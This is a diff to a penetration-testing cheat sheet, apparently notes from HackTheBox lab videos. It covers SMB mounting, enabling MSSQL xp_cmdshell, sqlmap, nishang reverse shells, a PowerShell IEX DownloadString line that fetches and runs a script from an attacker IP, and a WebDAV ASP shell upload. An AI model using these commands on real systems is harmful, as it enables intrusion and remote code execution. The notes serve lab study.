@@ -213,15 +213,22 @@ to verify it is behaving like an smtp server
 
 *smbclient* - ftp like smb client
 
+*mount* - Mount an smb share (Ex from HTP Tally: mount -t cifs -o username=Finance //10.10.10.59/ACCT /mnt/smb)
+
 *mssqlclient.py* - script to remotely connect to MSSQL server 
 
+*sqsh* - Connect to MSSQl server. Options are -S host:port -U username -P password. Can turn on xp_cmdshell (watch HTP Tally)
+
 *sqlmap* - Test a site for SQL injection vulnerabilities. Recommended to capture a POST or GET request and let sqlmap parse it for you https://sneakerhax.com/tool-tips-sqlmap-with-post-requests/
+
+*nishang* - folder for powershell reverse shell scripts. (HTP tally and other videos
 
 ## Infiltration/Exfiltration
 ```
 wget
 Windows powershell version of wget ex:
 IEX(New-Object Net.WebClient).DownloadString('http://10.10.14.15:8000/PowerUp.ps1')
+  -- If you are in cmd.exe, or using xp_cmdshell, you need to type "powershell" first and put the whole command in quotes
 curl - piping curl output to bash will allow you to execute file without downloading. Can also upload files to webserver
 base64 encode file, copy contents, then paste where needed
 See if tftp or ftp are running and connect with them
@@ -252,6 +259,7 @@ cadaver <target>
 dav:/> put shell.asp.txt
 dav:/> copy shell.asp.txt shell.asp;.txt # alternative to `copy` is `move`
 ```
+  * Sharepoint has its own wordlists under /usr/share/seclists/Web-Content. A good site layout default page is /_layouts/viewlsts.aspx 
   
 * Webmin
   * not really a CMS, but it is a web based interface for Unix system administration
